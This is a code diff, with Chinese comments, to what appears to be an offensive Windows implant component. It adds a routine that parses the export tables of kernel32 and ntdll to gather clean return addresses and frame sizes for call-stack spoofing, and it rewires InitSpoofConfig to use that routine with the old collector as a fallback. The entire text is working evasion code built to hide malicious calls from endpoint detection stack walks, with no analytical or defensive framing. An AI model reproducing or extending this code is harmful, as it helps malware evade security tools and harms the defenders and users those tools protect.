@@ -292,7 +292,86 @@ static BOOL FindJmpRbxFrame(HMODULE ntdllMod, PVOID* outGad, DWORD* outSize) {
     return FALSE;
 }
 
-/** @brief 从指定系统模块收集多个带合法 call 返回地址的干净中间栈帧 */
+/** @brief 从指定系统模块的导出表（EAT）中收集带合法 call 返回地址的干净中间栈帧 */
+static VOID CollectExportedCallFrames(
+    HMODULE      mod,
+    PVOID        excludeRet,
+    SPOOF_FRAME* pool,
+    DWORD        maxTotal,
+    DWORD        maxFromMod,
+    DWORD*       ioCount) {
+    SectionInfo       text = { 0 };
+    PRUNTIME_FUNCTION table = NULL;
+    DWORD             count = 0;
+
+    if (!mod || !pool || !ioCount || *ioCount >= maxTotal) {
+        return;
+    }
+    if (!GetModuleTextSection(mod, &text) || !GetModulePdata(mod, &table, &count)) {
+        return;
+    }
+
+    PBYTE modBase  = (PBYTE)mod;
+    PBYTE ntHeader = modBase + *(PDWORD)(modBase + 0x3C);
+    DWORD eatRva   = *(PDWORD)(ntHeader + 0x18 + 0x70);
+    DWORD eatSize  = *(PDWORD)(ntHeader + 0x18 + 0x70 + 4);
+    if (eatRva == 0 || eatSize == 0) {
+        return;
+    }
+
+    PBYTE  eatDir      = modBase + eatRva;
+    DWORD  numNames    = *(PDWORD)(eatDir + 0x18);
+    PDWORD addrFuncs   = (PDWORD)(modBase + *(PDWORD)(eatDir + 0x1C));
+    PWORD  addrOrds    = (PWORD)(modBase + *(PDWORD)(eatDir + 0x24));
+    PBYTE  textStart   = text.addr;
+    PBYTE  textEnd     = text.addr + text.size;
+    DWORD  textRvaMin  = (DWORD)(textStart - modBase);
+    DWORD  textRvaMax  = (DWORD)(textEnd - modBase);
+    DWORD  added       = 0;
+    DWORD  step        = numNames > 128 ? numNames / 64 : 1;
+
+    for (DWORD i = 0; i < numNames && *ioCount < maxTotal && added < maxFromMod; i += step) {
+        DWORD funcRva = addrFuncs[addrOrds[i]];
+        if (funcRva >= eatRva && funcRva < eatRva + eatSize) {
+            continue;
+        }
+        if (funcRva < textRvaMin || funcRva >= textRvaMax) {
+            continue;
+        }
+
+        PRUNTIME_FUNCTION rf = LookupRuntimeFunction(table, count, funcRva);
+        if (!rf || rf->BeginAddress != funcRva) {
+            continue;
+        }
+
+        DWORD frameSize = 0;
+        BYTE  prologSize = 0;
+        if (!CalcUnwindFrameSize(modBase, rf, &frameSize, &prologSize) || frameSize < 0x28) {
+            continue;
+        }
+
+        PVOID retAddr = NULL;
+        if (!FindCallAfterInFunc(modBase, textStart, textEnd, rf, prologSize, &retAddr) || retAddr == excludeRet) {
+            continue;
+        }
+
+        BOOL dup = FALSE;
+        for (DWORD j = 0; j < *ioCount; j++) {
+            if (pool[j].RetAddr == retAddr) {
+                dup = TRUE;
+                break;
+            }
+        }
+        if (!dup) {
+            pool[*ioCount].RetAddr = retAddr;
+            pool[*ioCount].FrameSize = frameSize;
+            (*ioCount)++;
+            added++;
+        }
+    }
+}
+
+/** @brief 从指定系统模块收集多个带合法 call 返回地址的干净中间栈帧（回退路径） */
 static VOID CollectCleanCallFrames(
     HMODULE      mod,
     PVOID        excludeRet,
@@ -388,8 +467,12 @@ BOOL InitSpoofConfig(VOID) {
         return FALSE;
     }
 
-    CollectCleanCallFrames(pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
-    CollectCleanCallFrames(pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+    CollectExportedCallFrames(pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+    CollectExportedCallFrames(pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+    if (cfg.Frame1PoolCount == 0) {
+        CollectCleanCallFrames(pKernel32, cfg.BaseThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+        CollectCleanCallFrames(pNtdll, cfg.RtlThreadRet, cfg.Frame1Pool, CHARON_SPOOF_POOL_SIZE, 4, &cfg.Frame1PoolCount);
+    }
     if (cfg.Frame1PoolCount == 0) {
         return FALSE;
     }
